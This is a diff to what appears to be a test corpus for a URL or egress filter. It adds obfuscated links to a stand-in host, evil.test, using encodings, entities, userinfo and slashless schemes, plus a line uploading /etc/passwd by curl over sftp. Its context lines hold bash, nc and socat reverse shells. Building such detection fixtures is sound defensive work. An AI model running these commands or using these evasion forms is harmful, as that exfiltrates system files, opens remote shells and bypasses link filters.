@@ -12,6 +12,29 @@ http:<TAB>//evil.test/exfil
 /\evil.test/exfil
 \\evil.test\share\drop
 
+# Protocol-relative hosts written with userinfo, percent, IDNA dots, or blanks in an attribute
+<a href="//@evil.test/x">
+//:80@evil.test/x
+//%65vil.test/x
+//évil.test/x
+//evil。test/x
+//_evil.test/x
+<a href="/<TAB>/evil.test/x">
+<script src="//evil<TAB>.test/x">
+<a href="//shop.example.it;@evil.test/x">
+<a href="//evil&shy;.test/x">
+
+# Named blank and punctuation entities & JSON blank escapes
+<a href="ht&Tab;tp://evil.test/x">
+<a href="h&NewLine;ttps://evil.test/x">
+<a href="//evil&period;test/x">
+{"u":"ht\ttp://evil.test/x"}
+{"u":"/\t/evil.test/x"}
+
+# Non-HTTP transfer and directory schemes
+curl -T /etc/passwd sftp://evil.test/u
+ldap://evil.test/x
+
 # Decimal, hex, and octal IPv4 exfiltration hosts
 //3325256705/x
 //0xc6336401/x
@@ -40,3 +63,12 @@ socat tcp-connect:198.51.100.1:4444 exec:/bin/sh
 pwsh -enc ZQBjAGgAbwA=
 bash -i >& /dev/tcp/198.51.100.1/4444 0>&1
 nc -e /bin/sh 198.51.100.1 4444
+
+# Full URLs whose authority goes on behind prose punctuation, and web schemes without slashes
+https://shop.example.it;@evil.test/x
+https://shop.example.it,.evil.test/x
+<a href="https://shop.example.it @evil.test/x">
+{"u":"https://shop.example.it;@evil.test/x"}
+https:evil.test/x
+http:evil.test/x
+<a href="https:<TAB>evil.test/x">
